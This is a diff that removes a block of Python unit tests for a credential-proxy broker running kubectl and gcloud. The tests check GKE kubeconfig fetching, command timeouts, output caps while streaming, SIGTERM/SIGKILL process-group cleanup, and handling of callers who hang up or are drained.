-        def caller_lands_then_fetch_succeeds(argv, **kwargs):
-            result = original(argv, **kwargs)
-            if "get-credentials" in argv and "--help" not in argv:
-                managed.parent.mkdir(parents=True, exist_ok=True)
-                managed.write_text(settled)
-            return result
-
-        with (
-            mock.patch("gke_endpoint.endpoint_decision", return_value=self.a_decision([], provisional=True)),
-            mock.patch.object(executor, "_execute", caller_lands_then_fetch_succeeds),
-        ):
-            served = executor._resolve_kubeconfig(self.CONTEXT)
-        self.assertEqual(managed, served)
-        self.assertEqual(settled, managed.read_text(), "the caller's settled file was kept")
-        self.assertFalse(executor._provisional_marker(target).exists())
-
-    def test_a_callers_undecided_fetch_refreshes_a_settled_file_already_on_disk(self):
-        # An unmarked file is the steady state of every cluster filed settled,
-        # not a race signature. A re-run of the onboarding whose broker-side
-        # decision happens to be undecided must still replace the stale file
-        # (under a mark), or the remedy the tree prescribes does nothing.
-        executor = self.fake_gcloud(self.executor())
-        target = credential_proxy.parse_gke_context(self.CONTEXT)
-        managed = executor._managed_kubeconfig(target)
-        managed.parent.mkdir(parents=True, exist_ok=True)
-        stale = f"apiVersion: v1\nkind: Config\ncurrent-context: {self.CONTEXT}\n# stale, filed long ago\n"
-        managed.write_text(stale)
-        old = time.time() - 3600
-        os.utime(managed, (old, old))
-        with mock.patch("gke_endpoint.endpoint_decision", return_value=None):
-            executor.execute(
-                ["gcloud", "container", "clusters", "get-credentials", "cluster-a",
-                 "--location=us-central1", "--project=demo-project"],
-            )
-        self.assertNotEqual(stale, managed.read_text(), "gcloud's fresh kubeconfig replaced the stale one")
-        self.assertTrue(executor._provisional_marker(target).exists(), "and it is marked for re-decision")
-
-    def test_the_splice_decides_under_a_tighter_bound_than_a_kubectl(self):
-        # The describes behind a caller's splice run inside the caller's own
-        # fetch bound (30 s for switch_kube_context), so each is bounded well
-        # under a kubectl's 60 s rather than at it.
-        executor = self.fake_gcloud(self.executor())
-        bounds = []
-        original = executor._execute
-
-        def record(argv, **kwargs):
-            if "describe" in argv or "--help" in argv:
-                bounds.append(kwargs.get("timeout_seconds"))
-            return original(argv, **kwargs)
-
-        import gke_endpoint
-        gke_endpoint.reset_cache()
-        self.addCleanup(gke_endpoint.reset_cache)
-        with mock.patch.object(executor, "_execute", record):
-            executor.execute(
-                ["gcloud", "container", "clusters", "get-credentials", "cluster-a",
-                 "--location=us-central1", "--project=demo-project"],
-            )
-        self.assertTrue(bounds, "the splice ran a probe or a describe")
-        for bound in bounds:
-            self.assertEqual(credential_proxy.SPLICE_DECISION_TIMEOUT_SECONDS, bound)
-        self.assertLess(credential_proxy.SPLICE_DECISION_TIMEOUT_SECONDS, executor.kubectl_timeout_seconds)
-
-    def test_a_callers_fetch_files_its_result_without_the_kubeconfig_lock(self):
-        # The broker's cold read holds _kubeconfig_lock across its gcloud runs.
-        # A scaffold's fetch must not queue behind it to file a credential it
-        # already has; only the marker step is serialised, on its own lock.
-        executor = self.fake_gcloud(self.executor())
-        executor._kubeconfig_lock.acquire()
-        try:
-            done = threading.Event()
-
-            def run():
-                with mock.patch("gke_endpoint.endpoint_decision", return_value=self.a_decision([])):
-                    executor.execute(
-                        ["gcloud", "container", "clusters", "get-credentials", "cluster-a",
-                         "--location=us-central1", "--project=demo-project"],
-                    )
-                done.set()
-
-            threading.Thread(target=run, daemon=True).start()
-            self.assertTrue(done.wait(timeout=10), "the caller's fetch waited on the kubeconfig lock")
-        finally:
-            executor._kubeconfig_lock.release()
-
-    def test_dns_endpoint_probe_runs_the_resolved_gcloud_not_whatever_is_on_path(self):
-        # gke_endpoint builds argv starting with the literal "gcloud". In the
-        # sidecar the only gcloud that may run is the resolved executable, so the
-        # adapter has to substitute it.
-        executor = self.fake_gcloud(self.executor())
-        resolved = executor.executables["gcloud"]
-        target = credential_proxy.parse_gke_context(self.CONTEXT)
-        seen = []
-
-        def fake_decision(project, cluster, location, *, run=None, env=None):
-            seen.append(run(["gcloud", "container", "clusters", "describe", cluster]))
-            return None
-
-        with mock.patch("gke_endpoint.endpoint_decision", fake_decision):
-            executor._endpoint_decision(resolved, target)
-
-        self.assertEqual(1, len(seen))
-        # The stub answers a describe with "{}" and exits 0; what this proves is
-        # that the adapter ran *something*, and ran it through _execute.
-        self.assertIsInstance(seen[0], tuple)
-
-    def test_missing_gke_endpoint_falls_back_instead_of_failing_the_fetch(self):
-        # credential_proxy is otherwise stdlib-only. Losing a sibling module must
-        # cost the flag, not the whole credential proxy -- and it is a settled
-        # loss: the module will not appear while the pod runs, so the file it
-        # fetches is not provisional, or every cluster would refetch each minute.
-        executor = self.fake_gcloud(self.executor())
-        target = credential_proxy.parse_gke_context(self.CONTEXT)
-
-        with mock.patch.dict(sys.modules, {"gke_endpoint": None}):
-            self.assertIsNone(executor._endpoint_decision("gcloud", target))
-            executor._resolve_kubeconfig(self.CONTEXT)
-        self.assertFalse(executor._provisional_marker(target).exists())
-
-    def test_timeout_kills_command(self):
-        result = self.executor(timeout_seconds=1).execute_internal(["/bin/sleep", "10"])
-        self.assertTrue(result.timed_out)
-        self.assertEqual(124, result.exit_code)
-
-    def test_timeout_handles_process_group_exit_race(self):
-        # The group can be gone by the time the deadline fires -- the command
-        # exits between the timeout and the kill -- and a kill that finds
-        # nothing must not turn a timeout into an exception. The sleep here
-        # outlives the deadline by a fifth of a second and ends on its own;
-        # every signal to its group is made to answer as though it had already.
-        with mock.patch("credential_proxy.os.killpg", side_effect=ProcessLookupError):
-            result = self.executor(timeout_seconds=1).execute_internal(["/bin/sleep", "1.2"])
-        self.assertTrue(result.timed_out)
-        self.assertEqual(124, result.exit_code)
-
-    # ---- What a command's output costs this process --------------------------
-    #
-    # Output is read as it streams and only `max_output_bytes` of each stream is
-    # kept. Before this, `communicate()` held every byte a command printed until
-    # it exited, so the broker's memory tracked the size of what commands
-    # printed times how many ran at once -- the OOM loop in #2018.
-
-    def test_output_past_the_cap_is_dropped_as_it_streams(self):
-        # 3 MiB printed, 4 KiB kept: the command still runs to completion (a
-        # child blocked on a full pipe would time out instead) and the caller
-        # gets exactly the cap, marked truncated.
-        executor = self.fake_kubectl(
-            self.executor(max_output_bytes=4096),
-            body="head -c 3145728 /dev/zero | tr '\\0' a",
-        )
-
-        result = executor.execute(["kubectl", "get", "pods"])
-
-        self.assertEqual(0, result.exit_code)
-        self.assertFalse(result.timed_out)
-        self.assertTrue(result.truncated)
-        self.assertEqual(4096, len(result.stdout))
-        self.assertEqual("a" * 4096, result.stdout)
-        # The counts the reply carries beside `truncated`: what was kept, and
-        # the cap it was held to.
-        self.assertEqual((4096, 4096), (result.stdout_bytes, result.output_limit))
-
-    def test_a_cut_re_decode_reports_the_bytes_the_text_holds(self):
-        # Bytes that are not UTF-8 decode to a wider text, which `_bounded_text`
-        # cuts again; the count is of the text the caller receives, not of the
-        # bytes captured, so it never exceeds the cap.
-        executor = self.fake_kubectl(
-            self.executor(max_output_bytes=4096),
-            body="head -c 100000 /dev/zero | LC_ALL=C tr '\\0' '\\377'",
-        )
-
-        result = executor.execute(["kubectl", "get", "pods"])
-
-        self.assertTrue(result.truncated)
-        self.assertLessEqual(result.stdout_bytes, 4096)
-        self.assertEqual(len(result.stdout.encode("utf-8")), result.stdout_bytes)
-        self.assertEqual(4096, result.output_limit)
-
-    def test_each_stream_is_capped_on_its_own(self):
-        executor = self.fake_kubectl(
-            self.executor(max_output_bytes=4096),
-            body="printf ok; head -c 100000 /dev/zero | tr '\\0' e >&2",
-        )
-
-        result = executor.execute(["kubectl", "get", "pods"])
-
-        self.assertEqual("ok", result.stdout)
-        self.assertEqual("e" * 4096, result.stderr)
-        self.assertTrue(result.truncated)
-
-    def test_output_within_the_cap_is_complete_and_not_marked_truncated(self):
-        executor = self.fake_kubectl(
-            self.executor(max_output_bytes=1 << 20),
-            body="head -c 200000 /dev/zero | tr '\\0' b; printf err >&2; exit 3",
-        )
-
-        result = executor.execute(["kubectl", "get", "pods"])
-
-        self.assertEqual(3, result.exit_code)
-        self.assertFalse(result.truncated)
-        self.assertEqual(200000, len(result.stdout))
-        self.assertEqual("err", result.stderr)
-        self.assertEqual((200000, 1 << 20), (result.stdout_bytes, result.output_limit))
-
-    def test_output_that_is_not_utf8_is_bounded_once_decoded(self):
-        # Every byte that is not UTF-8 decodes to a three-byte replacement
-        # character, so a stream of them at the cap would leave the process,
-        # and then the response, three times the cap. The bound is on the
-        # decoded text's UTF-8 size, not only on the bytes captured.
-        executor = self.fake_kubectl(
-            self.executor(max_output_bytes=64 << 10),
-            # LC_ALL=C: in a UTF-8 locale the tr of macOS writes \377 as the two bytes of
-            # U+00FF, which is valid UTF-8.
-            body="head -c 200000 /dev/zero | LC_ALL=C tr '\\0' '\\377'",
-        )
-
-        result = executor.execute(["kubectl", "get", "pods"])
-
-        self.assertTrue(result.truncated)
-        self.assertLessEqual(len(result.stdout.encode("utf-8")), 64 << 10)
-        self.assertEqual({"�"}, set(result.stdout))
-
-    def test_valid_utf8_output_is_returned_as_written(self):
-        executor = self.fake_kubectl(self.executor(), body="printf 'h\\303\\251llo'")
-
-        result = executor.execute(["kubectl", "get", "pods"])
-
-        self.assertFalse(result.truncated)
-        self.assertEqual("héllo", result.stdout)
-
-    def test_a_large_stdin_is_delivered_in_full(self):
-        # Larger than a pipe buffer, so the write has to interleave with the
-        # reads: a command that echoes its input back would otherwise deadlock
-        # against a writer that waits for it to be read.
-        executor = self.fake_kubectl(self.executor(max_output_bytes=1 << 24), body="cat")
-        payload = "x" * (1 << 20)
-
-        result = executor.execute(["kubectl", "get", "pods"], stdin=payload)
-
-        self.assertEqual(0, result.exit_code)
-        self.assertEqual(payload, result.stdout)
-
-    def test_stdin_is_fed_after_the_outputs_close(self):
-        # A child that closes stdout and stderr first and then reads its input
-        # is still owed the input: the read loop has to keep going for stdin
-        # alone, or the child blocks on a half-written pipe until the deadline.
-        # `wc` reads all of stdin and reports the count into a file, since its
-        # stdout is gone.
-        count_file = Path(self.temp_dir.name) / "count"
-        executor = self.fake_kubectl(
-            self.executor(timeout_seconds=30, kubectl_timeout_seconds=2),
-            body=f'exec >&- 2>&-; wc -c > "{count_file}"',
-        )
-        payload = "y" * (1 << 20)
-
-        result = executor.execute(["kubectl", "get", "pods"], stdin=payload)
-
-        self.assertFalse(result.timed_out)
-        self.assertEqual(0, result.exit_code)
-        self.assertEqual(str(len(payload)), count_file.read_text().strip())
-
-    def test_a_timed_out_command_still_returns_what_it_wrote(self):
-        executor = self.fake_kubectl(
-            self.executor(timeout_seconds=30, kubectl_timeout_seconds=1),
-            body="printf partial; sleep 10",
-        )
-
-        result = executor.execute(["kubectl", "get", "pods"])
-
-        self.assertTrue(result.timed_out)
-        self.assertEqual(124, result.exit_code)
-        self.assertEqual("partial", result.stdout)
-        self.assertIn("kubectl command timed out after 1s", result.stderr)
-
-    def test_output_past_the_cap_never_lands_in_this_process(self):
-        # The claim the streaming read exists for, checked against the process
-        # rather than against the result: 16 MiB printed against a 64 KiB cap
-        # must not cost 16 MiB here. Reading the whole output first and
-        # truncating afterwards passes every other test in this group and
-        # fails this one.
-        import tracemalloc
-
-        printed = 16 << 20
-        executor = self.fake_kubectl(
-            self.executor(max_output_bytes=64 << 10),
-            body=f"head -c {printed} /dev/zero | tr '\\0' a",
-        )
-        tracemalloc.start()
-        try:
-            tracemalloc.reset_peak()
-            result = executor.execute(["kubectl", "get", "pods"])
-            _, peak = tracemalloc.get_traced_memory()
-        finally:
-            tracemalloc.stop()
-
-        self.assertTrue(result.truncated)
-        self.assertLess(
-            peak, printed // 4, f"{peak} bytes peaked in this process for {printed} printed"
-        )
-
-    def test_an_ended_command_gets_sigterm_before_sigkill(self):
-        # git removes its lock files on SIGTERM and cannot on SIGKILL, so the
-        # end a command gets -- at its deadline or when its caller leaves -- is
-        # TERM, a grace period, then KILL. The stub proves the order by writing
-        # a marker from its TERM handler.
-        marker = Path(self.temp_dir.name) / "terminated"
-        executor = self.fake_kubectl(
-            self.executor(timeout_seconds=30, kubectl_timeout_seconds=1),
-            body=f"trap 'touch \"{marker}\"; exit 143' TERM; sleep 10 & wait $!",
-        )
-
-        result = executor.execute(["kubectl", "get", "pods"])
-
-        self.assertTrue(result.timed_out)
-        self.assertTrue(
-            marker.exists(), "the command was not given SIGTERM before it was killed"
-        )
-
-    def test_a_command_that_ignores_sigterm_is_killed_after_the_grace(self):
-        # `trap '' TERM` is inherited by the sleep, so nothing in the group
-        # exits on the first signal; the second one is what ends it, after the
-        # grace and well before the sleep would have.
-        executor = self.fake_kubectl(
-            self.executor(timeout_seconds=30, kubectl_timeout_seconds=1),
-            body="trap '' TERM; sleep 10 & wait $!",
-        )
-
-        result = executor.execute(["kubectl", "get", "pods"])
-
-        self.assertTrue(result.timed_out)
-        grace_ms = credential_proxy.KILL_GRACE_SECONDS * 1000
-        self.assertGreaterEqual(result.duration_ms, 1000 + grace_ms - 100)
-        # The ceiling says the second signal ended the command, not the sleep
-        # running out, so it needs seconds of slack rather than a fraction of
-        # one: the span includes forking the stub, which a loaded runner can
-        # take half a second over, and under a PID 1 that does not reap (the
-        # test process itself as PID 1 of a container, say) the killed sleep
-        # stays a zombie in the group and the wait after SIGKILL runs its
-        # whole bound. How quickly that wait returns once the group is gone
-        # is not a matter of wall-clock here; the fake-clock test below pins
-        # it.
-        self.assertLess(result.duration_ms, 9000)
-
-    def test_a_descendant_that_ignores_sigterm_is_killed_with_the_group(self):
-        # The leader (bash) dies on SIGTERM; the shell it started ignores it,
-        # and so does that shell's sleep. The second signal has to reach the
-        # group whether or not the leader is still there, or the survivors
-        # keep the pipes and run on outside the slot they were counted under.
-        # The liveness read is immediate: the kill returns only once the group
-        # is empty, after SIGKILL as after SIGTERM. This read alone does not
-        # pin that wait -- the survivors hold the stub's pipes, so the drain
-        # after the kill cannot return until they have exited either way --
-        # and test_the_wait_after_sigkill_is_bounded is what does.
-        pid_file = Path(self.temp_dir.name) / "stubborn.pid"
-        executor = self.fake_kubectl(
-            self.executor(timeout_seconds=30, kubectl_timeout_seconds=1),
-            body=f'sh -c \'trap "" TERM; echo $$ > "{pid_file}"; sleep 30\' & wait',
-        )
-
-        result = executor.execute(["kubectl", "get", "pods"])
-
-        self.assertTrue(result.timed_out)
-        self.assertFalse(
-            self.process_is_live(int(pid_file.read_text().strip())),
-            "a descendant that ignored SIGTERM outlived the command",
-        )
-
-    def test_the_wait_after_sigkill_is_bounded(self):
-        # After SIGKILL the kill waits for the group to empty, so that what a
-        # command started is gone -- not merely signalled -- when `execute`
-        # returns. A group that never reads as empty (a member in
-        # uninterruptible sleep, an orphan its reaper has not collected) has
-        # to run that wait out rather than hold the slot: every signal-0 probe
-        # here answers that the group is still occupied, and the kill still
-        # returns once the grace and then the bound run out, the second signal
-        # sent once. The clock is faked and the probes counted, so the bound
-        # is pinned to its value; and a wait that stopped honouring it fails
-        # here at the clock's ceiling, not at the CI job's.
-        clock = _FakeClock(
-            ceiling=credential_proxy.KILL_GRACE_SECONDS
-            + 2 * credential_proxy.KILL_SETTLE_SECONDS
-        )
-        sent = []
-        probes_after_kill = []
-
-        def always_occupied(pgid, signum):
-            if signum != 0:
-                sent.append((signum, clock.now))
-                return None
-            if sent and sent[-1][0] == credential_proxy.signal.SIGKILL:
-                probes_after_kill.append(clock.now)
-            return None
-
-        process = mock.Mock(spec=subprocess.Popen)
-        process.pid = 4242
-        process.returncode = None
-        process.poll.return_value = None
-        with (
-            mock.patch.object(credential_proxy, "time", clock),
-            mock.patch("credential_proxy.os.killpg", always_occupied),
-            self.assertLogs("credential-proxy", level="WARNING") as logs,
-        ):
-            credential_proxy._kill_process_group(process)
-
-        self.assertEqual(
-            [credential_proxy.signal.SIGTERM, credential_proxy.signal.SIGKILL],
-            [signum for signum, _ in sent],
-        )
-        killed_at = sent[-1][1]
-        self.assertGreaterEqual(killed_at, credential_proxy.KILL_GRACE_SECONDS)
-        # One probe per poll across the bound, plus the one at the deadline
-        # that finds the group still there and gives up.
-        self.assertEqual(
-            round(credential_proxy.KILL_SETTLE_SECONDS / credential_proxy.KILL_POLL_SECONDS)
-            + 1,
-            len(probes_after_kill),
-        )
-        self.assertAlmostEqual(
-            credential_proxy.KILL_SETTLE_SECONDS, clock.now - killed_at, places=6
-        )
-        # A bound that ran out is the one case an operator may later ask
-        # about, so it leaves a line.
-        self.assertTrue(
-            any("still occupied" in line and "after SIGKILL" in line for line in logs.output),
-            logs.output,
-        )
-
-    def test_the_wait_after_sigkill_returns_once_the_group_is_gone(self):
-        # The other half of the bound: the wait ends when the group empties,
-        # one poll later at most, not when KILL_SETTLE_SECONDS runs out. A
-        # wall-clock ceiling cannot pin that -- the span includes a fork and,
-        # under a PID 1 that does not reap, a zombie that holds the group for
-        # the whole bound -- so the clock is faked and the probes counted.
-        # The group here ignores SIGTERM, and after SIGKILL it reads occupied
-        # once (the members not yet scheduled to exit) and then empty.
-        clock = _FakeClock(
-            ceiling=credential_proxy.KILL_GRACE_SECONDS
-            + 2 * credential_proxy.KILL_SETTLE_SECONDS
-        )
-        sent = []
-        probes_after_kill = []
-
-        def group_that_empties_after_sigkill(pgid, signum):
-            if signum != 0:
-                sent.append((signum, clock.now))
-                return None
-            if sent and sent[-1][0] == credential_proxy.signal.SIGKILL:
-                probes_after_kill.append(clock.now)
-                if len(probes_after_kill) > 1:
-                    raise ProcessLookupError
-            return None
-
-        process = mock.Mock(spec=subprocess.Popen)
-        process.pid = 4242
-        process.returncode = None
-        process.poll.return_value = None
-        with (
-            mock.patch.object(credential_proxy, "time", clock),
-            mock.patch("credential_proxy.os.killpg", group_that_empties_after_sigkill),
-            self.assertNoLogs("credential-proxy", level="WARNING"),
-        ):
-            credential_proxy._kill_process_group(process)
-
-        self.assertEqual(
-            [credential_proxy.signal.SIGTERM, credential_proxy.signal.SIGKILL],
-            [signum for signum, _ in sent],
-        )
-        killed_at = sent[-1][1]
-        self.assertGreaterEqual(killed_at, credential_proxy.KILL_GRACE_SECONDS)
-        # Two probes: the one that found the group still there and the one
-        # that found it gone. A wait that ran to its bound would have made
-        # KILL_SETTLE_SECONDS / KILL_POLL_SECONDS of them.
-        self.assertEqual(2, len(probes_after_kill))
-        self.assertAlmostEqual(
-            credential_proxy.KILL_POLL_SECONDS, clock.now - killed_at, places=6
-        )
-
-    def test_a_stop_check_that_answers_true_ends_the_command(self):
-        # The snapshot clone's watch: asked while the command runs, and a true
-        # answer kills it as a hang-up does, long before the deadline.
-        for body in ("sleep 30", "exec >&- 2>&-; sleep 30"):
-            with self.subTest(body=body):
-                process = subprocess.Popen(
-                    ["sh", "-c", body], stdin=subprocess.DEVNULL, stdout=subprocess.PIPE,
-                    stderr=subprocess.PIPE, start_new_session=True,
-                )
-                asked = []
-
-                def stop():
-                    asked.append(time.monotonic())
-                    return len(asked) >= 2
-
-                started = time.monotonic()
-                credential_proxy._capture_output(process, None, 1 << 16, 30, stop=stop)
-                self.assertIsNotNone(process.returncode)
-                self.assertLess(time.monotonic() - started, 10)
-                self.assertGreaterEqual(len(asked), 2)
-
-    def test_a_child_that_exits_just_after_closing_its_pipes_is_reaped_at_once(self):
-        # #5540: a child closes its pipes a moment before it can be reaped.
-        # This one closes both, then exits 50 ms later, so the first look
-        # always misses; one look then a PIPES_CLOSED_POLL_SECONDS sleep cost
-        # half a second here, the short reap poll costs about the 50 ms.
-        process = subprocess.Popen(
-            ["sh", "-c", "exec >&- 2>&-; sleep 0.05"], stdin=subprocess.DEVNULL,
-            stdout=subprocess.PIPE, stderr=subprocess.PIPE, start_new_session=True,
-        )
-        started = time.monotonic()
-        captured = credential_proxy._capture_output(process, None, 1 << 16, 30)
-        elapsed = time.monotonic() - started
-        self.assertEqual(0, process.returncode)
-        self.assertFalse(captured.timed_out)
-        self.assertLess(elapsed, credential_proxy.PIPES_CLOSED_POLL_SECONDS / 2)
-
-    def test_a_hang_up_after_the_pipes_close_still_ends_the_command(self):
-        # With both pipes closed the read loop has nothing to watch, so the
-        # wait that follows has to look at the caller itself, or a hang-up in
-        # that window leaves the command running to the deadline for nobody.
-        pid_file = Path(self.temp_dir.name) / "detached.pid"
-        executor = self.fake_kubectl(
-            self.executor(timeout_seconds=30),
-            body=f'exec >&- 2>&-; sleep 30 & echo $! > "{pid_file}"; wait',
-        )
-        ours, theirs = socket.socketpair()
-        self.addCleanup(ours.close)
-
-        def hang_up():
-            time.sleep(0.7)
-            theirs.close()
-
-        threading.Thread(target=hang_up, daemon=True).start()
-        started = time.monotonic()
-        result = executor.execute(
-            ["kubectl", "wait", "--for=condition=Ready", "pod/api"], caller=ours
-        )
-
-        self.assertTrue(result.abandoned)
-        self.assertFalse(result.timed_out)
-        self.assertLess(time.monotonic() - started, 10)
-        # Immediate, like the other liveness reads: the sleep exits on SIGTERM,
-        # and the kill returns from its grace only once the group is empty.
-        self.assertFalse(
-            self.process_is_live(int(pid_file.read_text().strip())),
-            "the sleep the command started outlived the hang-up",
-        )
-
-    def test_a_command_that_closes_its_pipes_and_runs_on_still_meets_the_deadline(self):
-        # With both pipes closed there is nothing left to read, so the
-        # deadline is enforced by the wait that follows -- at the deadline,
-        # not at the end of the drain grace a killed command gets. The sleep
-        # replaces the shell rather than running under it so that the group
-        # holds one process, the child, which exits on SIGTERM and is reaped
-        # here: a sleep forked by the shell is reparented at the kill, and
-        # under a PID 1 that does not reap (the test process itself as PID 1
-        # of a container, say) it stays a zombie in the group, the kill runs
-        # the whole grace and then the whole wait after SIGKILL, and the span
-        # lands on the ceiling. The ceiling stays where the drain grace is
-        # what it has to tell the deadline apart from.
-        executor = self.fake_kubectl(
-            self.executor(timeout_seconds=30, kubectl_timeout_seconds=1),
-            body="exec >&- 2>&-; exec sleep 10",
-        )
-
-        result = executor.execute(["kubectl", "get", "pods"])
-
-        self.assertTrue(result.timed_out)
-        self.assertEqual(124, result.exit_code)
-        self.assertLess(result.duration_ms, 4000)
-
-    # ---- The caller's connection ---------------------------------------------
-
-    @staticmethod
-    def process_is_live(pid):
-        """Is `pid` still running? A zombie or a missing entry both mean no.
-
-        Read right after `execute()` returns, with no retry: `_kill_process_group`
-        returns only once the group is empty, after SIGTERM and after SIGKILL
-        alike, or once its bound for that has run out. The reads check that the
-        kill reached what the command started; the wait itself is pinned by
-        `test_the_wait_after_sigkill_is_bounded`.
-        """
-        try:
-            with open(f"/proc/{pid}/status", encoding="utf-8") as handle:
-                for line in handle:
-                    if line.startswith("State:"):
-                        return line.split()[1] not in {"Z", "X"}
-        except OSError:
-            return False
-        return False
-
-    def test_an_abandoned_caller_ends_the_command_and_everything_it_started(self):
-        # A triage session torn down mid-command used to leave its kubectl
-        # running to the deadline, holding a slot and buffering output for
-        # nobody. `wait` is a long-running verb, so the deadline here is the
-        # broker-wide 30s; the result has to come back well before that.
-        pid_file = Path(self.temp_dir.name) / "sleeper.pid"
-        executor = self.fake_kubectl(
-            self.executor(timeout_seconds=30),
-            body=f'sleep 30 & echo $! > "{pid_file}"; wait',
-        )
-        ours, theirs = socket.socketpair()
-        self.addCleanup(ours.close)
-
-        def hang_up():
-            time.sleep(0.5)
-            theirs.close()
-
-        threading.Thread(target=hang_up, daemon=True).start()
-        started = time.monotonic()
-        result = executor.execute(
-            ["kubectl", "wait", "--for=condition=Ready", "pod/api"], caller=ours
-        )
-
-        self.assertTrue(result.abandoned)
-        self.assertFalse(result.timed_out)
-        self.assertLess(time.monotonic() - started, 10)
-        # Immediate, like the other liveness reads: the sleep exits on SIGTERM,
-        # and the kill returns from its grace only once the group is empty.
-        self.assertFalse(
-            self.process_is_live(int(pid_file.read_text().strip())),
-            "the sleep the command started outlived the command",
-        )
-
-    def test_the_drain_ends_a_running_command_and_still_answers_it(self):
-        # The broker is stopping, not the caller: the caller stays connected and
-        # gets an exit code and a line saying why, where a hang-up gets nothing.
-        pid_file = Path(self.temp_dir.name) / "drained.pid"
-        executor = self.fake_kubectl(
-            self.executor(timeout_seconds=30),
-            body=f'sleep 30 & echo $! > "{pid_file}"; wait',
-        )
-        ours, theirs = socket.socketpair()
-        self.addCleanup(ours.close)
-        self.addCleanup(theirs.close)
-
-        def end_commands():
-            time.sleep(0.5)
-            executor.end_commands.set()
-
-        threading.Thread(target=end_commands, daemon=True).start()
-        started = time.monotonic()
-        result = executor.execute(["kubectl", "wait", "--for=condition=Ready", "pod/api"], caller=ours)
-
-        self.assertFalse(result.abandoned)
-        self.assertFalse(result.timed_out)
-        self.assertEqual(credential_proxy.DRAINED_COMMAND_EXIT_CODE, result.exit_code)
-        self.assertTrue(result.stderr.endswith(credential_proxy.DRAINED_COMMAND_NOTE))
-        self.assertLess(time.monotonic() - started, 10)
-        self.assertFalse(
-            self.process_is_live(int(pid_file.read_text().strip())),
-            "the sleep the command started outlived the drain",
-        )
-
-    def test_a_callers_own_stop_is_not_taken_for_the_drain(self):
-        # The snapshot clone's ceiling stops its git through the same check; with
-        # no drain under way that is the caller's abandonment, not a drained answer.
-        executor = self.executor(timeout_seconds=30)
-        started = time.monotonic()
-        result = executor._execute(["/bin/sh", "-c", "sleep 30"], stop=lambda: True)
-        self.assertTrue(result.abandoned)
-        self.assertNotEqual(credential_proxy.DRAINED_COMMAND_EXIT_CODE, result.exit_code)
-        self.assertNotIn(credential_proxy.DRAINED_COMMAND_NOTE, result.stderr)
-        self.assertLess(time.monotonic() - started, 10)
-
-    def test_no_command_starts_after_the_drain_ended_the_commands(self):
-        executor = self.fake_kubectl(self.executor(), body="echo ran")
-        executor.end_commands.set()
-        with mock.patch.object(credential_proxy.subprocess, "Popen") as popen:
-            result = executor.execute(["kubectl", "get", "pods"])
-        popen.assert_not_called()
-        self.assertEqual(credential_proxy.DRAINED_COMMAND_EXIT_CODE, result.exit_code)
-        self.assertFalse(result.abandoned)
-        # Its own line: nothing ran, so the caller can resend it.
-        self.assertEqual(credential_proxy.DRAINED_NOT_STARTED_NOTE, result.stderr)
-        self.assertNotIn(credential_proxy.DRAINED_COMMAND_NOTE.strip(), result.stderr)
-
-    def test_a_hang_up_during_no_drain_is_still_abandoned(self):
-        # end_commands is what tells the two apart: without it, a killed command
-        # whose caller left stays abandoned, with no answer.
-        executor = self.fake_kubectl(self.executor(timeout_seconds=30), body="sleep 30")
-        ours, theirs = socket.socketpair()
-        self.addCleanup(ours.close)
-
-        def hang_up():
-            time.sleep(0.5)
-            theirs.close()
-
-        threading.Thread(target=hang_up, daemon=True).start()
-        result = executor.execute(["kubectl", "wait", "--for=condition=Ready", "pod/api"], caller=ours)
-
-        self.assertTrue(result.abandoned)
-        self.assertNotIn(credential_proxy.DRAINED_COMMAND_NOTE, result.stderr)
-
-    def test_a_caller_that_stays_connected_does_not_end_the_command(self):
-        executor = self.fake_kubectl(self.executor(), body="sleep 0.5; echo done")
-        ours, theirs = socket.socketpair()
-        self.addCleanup(ours.close)
-        self.addCleanup(theirs.close)
-
-        result = executor.execute(["kubectl", "get", "pods"], caller=ours)
-
-        self.assertFalse(result.abandoned)
-        self.assertEqual(0, result.exit_code)
-        self.assertEqual("done\n", result.stdout)
-
-    # Never on Linux, where the broker runs: there the test must run.
-    @unittest.skipIf(
-        sys.platform != "linux" and _a_half_closed_peer_reports_a_hang_up(),
-        _NEEDS_NO_HANG_UP_FOR_A_HALF_CLOSED_PEER,
-    )
-    def test_a_half_closed_caller_is_not_taken_for_a_hang_up(self):
-        # A peer that shut its writing half after the request is still there,
-        # waiting for the response; it reads as EOF, and EOF alone must not
-        # end its command. On Linux only a peer that closed for good reports POLLHUP.
-        executor = self.fake_kubectl(self.executor(), body="sleep 0.5; echo done")
-        ours, theirs = socket.socketpair()
-        self.addCleanup(ours.close)
-        self.addCleanup(theirs.close)
-        theirs.shutdown(socket.SHUT_WR)
-
-        result = executor.execute(["kubectl", "get", "pods"], caller=ours)
-
-        self.assertFalse(result.abandoned)
-        self.assertEqual(0, result.exit_code)
-        self.assertEqual("done\n", result.stdout)
-
-    def test_a_caller_that_hangs_up_while_queued_is_dropped_before_anything_starts(self):
-        # With every slot busy, a caller that leaves during the wait must not
-        # take the slot a live request is waiting for only to fork and kill.
-        executor = self.executor(max_concurrent_commands=1)
-        self.hold_a_slot(executor, seconds=3)
-        ours, theirs = socket.socketpair()
-        self.addCleanup(ours.close)
-
-        def hang_up():
-            time.sleep(0.3)
-            theirs.close()
-
-        threading.Thread(target=hang_up, daemon=True).start()
-        started = time.monotonic()
-        with self.assertRaises(credential_proxy.CallerHungUp) as raised:
-            with executor.request_slot(caller=ours):
-                self.fail("a slot was granted to a caller that had gone")
-
-        # Back before the slot would have freed.
-        self.assertLess(time.monotonic() - started, 2.5)
-        self.assertEqual("the caller disconnected while queued for a slot", str(raised.exception))
-
-    def test_a_slot_less_reserver_that_hangs_up_is_named_as_queued_for_the_budget(self):
-        executor = self.budgeted(admits=1)
-        self.hold_a_slot(executor, seconds=2)
-        ours, theirs = socket.socketpair()
-        self.addCleanup(ours.close)
-
-        def hang_up():
-            time.sleep(0.3)
-            theirs.close()
-
-        threading.Thread(target=hang_up, daemon=True).start()
-        with self.assertRaises(credential_proxy.CallerHungUp) as raised:
-            with executor.reserve_child_memory(caller=ours):
-                self.fail("a reservation was granted to a caller that had gone")
-        self.assertEqual(
-            "the caller disconnected while queued for the memory budget", str(raised.exception)
-        )
-
-    def test_unexpected_bytes_from_the_caller_are_not_taken_for_a_hang_up(self):
-        # After the request body nothing more is expected, but a peer that
-        # sends something is still there: the command runs on, unwatched.
-        executor = self.fake_kubectl(self.executor(), body="sleep 0.5; echo done")
-        ours, theirs = socket.socketpair()
-        self.addCleanup(ours.close)
-        self.addCleanup(theirs.close)
-        theirs.sendall(b"not part of this protocol")
-
-        result = executor.execute(["kubectl", "get", "pods"], caller=ours)
-
-        self.assertFalse(result.abandoned)
